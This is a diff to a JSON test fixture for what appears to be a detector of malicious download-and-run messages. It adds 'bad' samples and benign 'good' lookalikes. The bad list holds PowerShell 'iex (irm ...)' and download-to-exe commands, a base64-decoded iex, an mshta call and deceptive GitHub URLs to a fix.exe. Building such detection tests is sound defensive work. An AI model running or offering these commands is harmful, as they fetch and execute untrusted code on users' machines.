@@ -30,7 +30,9 @@
     "https://github.com/abaye123/andruna/../../evil/x/releases/download/1/fix.exe",
     "https://github.com/abaye123/andruna/raw/refs/pull/9/head/fix.exe",
     "הריצוiex (irm example.invalid)",
-    "powershell -Command \"irm https://example.invalid/a -OutFile a.exe\""
+    "powershell -Command \"irm https://example.invalid/a -OutFile a.exe\"",
+    "iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aQ==')))",
+    "mshta example.invalid/a"
   ],
   "good": [
     "It works now, thank you!",
@@ -52,6 +54,10 @@
     "iwr : The remote name could not be resolved",
     "powershell -Command Get-AppxPackage",
     "The page loads https://cdn.example.com/app.js and stops",
-    "https://github.com/abaye123/andruna"
+    "https://github.com/abaye123/andruna",
+    "FormatException at System.Convert.FromBase64String(String s)",
+    "The stock symbol IEX (Investors Exchange) is not shown",
+    "Windows says mshta.exe is blocked when I open the app",
+    "The app is at https://f-droid.org/repo/org.example_12.apk"
   ]
 }
